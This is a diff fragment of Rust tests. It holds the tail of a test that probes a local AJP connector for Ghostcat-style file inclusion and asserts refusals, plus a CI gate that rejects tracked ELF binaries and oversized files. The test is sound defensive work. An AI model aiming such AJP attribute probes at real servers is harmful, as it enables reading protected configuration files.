+    // Any other attribute is refused too (the pattern is closed, not merely include-free).
+    let (odd_status, _) = ajp_probe(port, serve, vec![("x-some-attr".into(), "1".into())]);
+    assert_eq!(odd_status, 403);
+    no_identity("clean refusal body", &primary2);
+    eprintln!(
+        "ghostcat fixture (clean): baseline {baseline2_status}/include {primary2_status}\
+         /unknown-attr {odd_status}"
+    );
+    let (xml_http2, _) = {
+        let r = reqwest::blocking::get(format!("{base}/WEB-INF/web.xml")).unwrap();
+        (r.status().as_u16(), 0usize)
+    };
+    assert_eq!(xml_http2, 404, "the HTTP half never changes between modes");
+    assert!(http_on_raw_port(port).is_empty());
+    drop(fx);
+
+    let _ = std::fs::remove_dir_all(&dir);
+    let _ = xml;
+}
+
+/// Send a real HTTP/1.1 request to a raw port and return the bytes that came back (empty = the
+/// connection was closed with no reply, which is the only acceptable answer from an AJP
+/// connector).
+fn http_on_raw_port(port: u16) -> Vec<u8> {
+    use std::io::{Read, Write};
+    let addr = std::net::SocketAddr::from((Ipv4Addr::LOCALHOST, port));
+    let Ok(mut s) = TcpStream::connect_timeout(&addr, Duration::from_secs(3)) else {
+        return Vec::new();
+    };
+    let _ = s.write_all(b"GET / HTTP/1.1\r\nHost: 127.0.0.1\r\nConnection: close\r\n\r\n");
+    let _ = s.set_read_timeout(Some(Duration::from_secs(3)));
+    let mut buf = Vec::new();
+    let _ = s.read_to_end(&mut buf);
+    buf
+}
+
+/// Ceiling for any single tracked file. The largest legitimate tracked file measured today is
+/// `CHANGELOG.md` at ~300 KB; what this gate exists to stop is a build product entering the index.
+/// The incident that prompted it: a lane left 191 MB of `readyhai` binaries in `./.localbin/`
+/// inside its worktree during the 2026-12 campaign. They stayed untracked only because the agent
+/// staged explicit paths — one `git add -A` away from a permanently bloated checkout.
+const TRACKED_FILE_CEILING_BYTES: u64 = 1024 * 1024;
+
+/// Append-only history files get a separate, higher allowance instead of exemption. Measured
+/// growth (`git cat-file -s` at the first commit touching it each day): `CHANGELOG.md` went
+/// 121,708 -> 310,753 bytes across 2026-12-22..30, ~21 KB/day sustained (~50 KB/day in the
+/// heaviest stretch); under a shared 1 MiB ceiling every CI run would red roughly five weeks of
+/// normal releasing later, and the panic text (written for binaries) would send whoever sees it
+/// to delete history. 8 MiB is ~26x the largest text file today and still 24x under the 191 MB
+/// incident -- append-only growth never plausibly reaches it. Allowance is by exact path, not by
+/// extension or suffix, so every other markdown file (`HISTORY.md`, `CHANGELOG.md.bak`, any copy
+/// under `docs/`) still walks the 1 MiB gate, and the ELF-magic arm outranks this allowance for
+/// every path including the exempted one.
+const APPEND_ONLY_ALLOWANCE_BYTES: u64 = 8 * 1024 * 1024;
+const APPEND_ONLY_PATHS: &[&str] = &["CHANGELOG.md"];
+
+/// Why a tracked path may not be committed, if it may not. Pure (path + bytes + size in, verdict
+/// out) so the gate itself can be pinned by small fixtures instead of a 2 MB test file.
+fn tracked_file_violation(rel: &str, head: &[u8], size: u64) -> Option<&'static str> {
+    if head.starts_with(b"\x7fELF") {
+        // The binary arm outranks every allowance: an ELF is a build product wherever it lives.
+        return Some("is a compiled binary (ELF magic)");
+    }
+    let ceiling = if APPEND_ONLY_PATHS.contains(&rel) {
+        APPEND_ONLY_ALLOWANCE_BYTES
+    } else {
+        TRACKED_FILE_CEILING_BYTES
+    };
+    if size > ceiling {
+        return Some(if ceiling == APPEND_ONLY_ALLOWANCE_BYTES {
+            "exceeds the 8 MiB append-only allowance"
+        } else {
+            "exceeds the 1 MiB tracked-file ceiling"
+        });
+    }
+    None
+}
+
+#[test]
+fn no_tracked_file_is_a_compiled_binary_or_oversized() {
+    if Command::new("git").arg("--version").output().is_err() {
+        eprintln!("skipping: no git");
+        return;
+    }
+    // A `.git`-less source copy (release tarball, vendored copy) has no index to gate: skip,
+    // the way the other git-dependent tests here skip, instead of failing on checkout shape.
+    let inside = Command::new("git")
+        .current_dir(crate_root())
+        .args(["rev-parse", "--is-inside-work-tree"])
+        .output();
+    if !inside.map(|o| o.status.success()).unwrap_or(false) {
+        eprintln!("skipping: not a git work tree");
+        return;
+    }
+    let root = crate_root();
+    let out = Command::new("git")
+        .current_dir(&root)
+        .args(["ls-files", "-z"])
+        .output()
+        .expect("`git ls-files` must run in a checkout");
+    assert!(out.status.success(), "`git ls-files -z` failed");
+    let mut checked = 0usize;
+    for raw in out.stdout.split(|b| *b == 0) {
+        if raw.is_empty() {
+            continue;
+        }
+        // A non-UTF-8 filename is itself reportable with its bytes attached, not an unlabelled panic.
+        let Ok(rel) = std::str::from_utf8(raw) else {
+            panic!(
+                "tracked path is not valid UTF-8: {:?}; rename it",
+                String::from_utf8_lossy(raw)
+            );
+        };
+        let p = root.join(rel);
+        // A tracked-but-absent path is a dirty checkout, not a size or format violation.
+        let Ok(md) = std::fs::metadata(&p) else {
+            continue;
+        };
+        if !md.is_file() {
+            continue;
+        }
+        let mut f = std::fs::File::open(&p)
+            .unwrap_or_else(|e| panic!("cannot read tracked file `{rel}`: {e}"));
+        // `read` may legally short-read; a partial header would wave an ELF past the magic arm.
+        let mut head = [0u8; 8];
+        let mut n = 0usize;
+        while n < head.len() {
+            match std::io::Read::read(&mut f, &mut head[n..]) {
+                Ok(0) | Err(_) => break,
+                Ok(got) => n += got,
+            }
+        }
+        if let Some(why) = tracked_file_violation(rel, &head[..n], md.len()) {
+            panic!(
+                "tracked file `{rel}` {why}; build products and scratch must stay out of the \
+                 index (scratch belongs outside the worktree; commit explicit paths, never \
+                 `git add -A`)"
+            );
+        }
+        checked += 1;
+    }
+    assert!(
+        checked > 500,
+        "sanity: expected the repo's ~1k tracked files, saw {checked}"
+    );
+}
+
+#[test]
+fn the_tracked_file_gate_flags_bins_and_bloat_but_not_ordinary_text() {
+    // an ELF header at any size is a violation, even a 4-byte one
+    assert_eq!(
+        tracked_file_violation("a.rs", b"\x7fELF", 4),
+        Some("is a compiled binary (ELF magic)")
+    );
+    // a fat ELF is caught by the magic first, on an exempt path too: the allowance is for text
+    assert_eq!(
+        tracked_file_violation(
+            "CHANGELOG.md",
+            b"\x7fELF\x02\x01\x01\x00",
+            TRACKED_FILE_CEILING_BYTES * 40
+        )
+        .unwrap(),
+        "is a compiled binary (ELF magic)"
+    );
+    // a plain text file one byte over the ceiling is the *size* violation
+    assert_eq!(
+        tracked_file_violation(
+            "docs/big.md",
+            b"# changelog",
+            TRACKED_FILE_CEILING_BYTES + 1
+        ),
+        Some("exceeds the 1 MiB tracked-file ceiling")
+    );
+    // the changelog allowance: a 4 MiB CHANGELOG.md passes where 4 MiB under any other path
+    // does not, and one byte past 8 MiB trips its own message
+    assert_eq!(
+        tracked_file_violation("CHANGELOG.md", b"# history", 4 * 1024 * 1024),
+        None
+    );
+    assert_eq!(
+        tracked_file_violation("docs/CHANGELOG.md", b"# history", 4 * 1024 * 1024).unwrap(),
+        "exceeds the 1 MiB tracked-file ceiling"
+    );
+    assert_eq!(
+        tracked_file_violation(
+            "CHANGELOG.md",
+            b"# history",
+            APPEND_ONLY_ALLOWANCE_BYTES + 1
+        )
+        .unwrap(),
+        "exceeds the 8 MiB append-only allowance"
+    );
+    // at the ceiling exactly it still fits, and ordinary files never trip
+    assert_eq!(
+        tracked_file_violation("src/main.rs", b"fn main() {}", 10),
+        None
+    );
+    assert_eq!(
+        tracked_file_violation("install.sh", b"#!/bin/sh\n", TRACKED_FILE_CEILING_BYTES),
+        None
+    );
 }
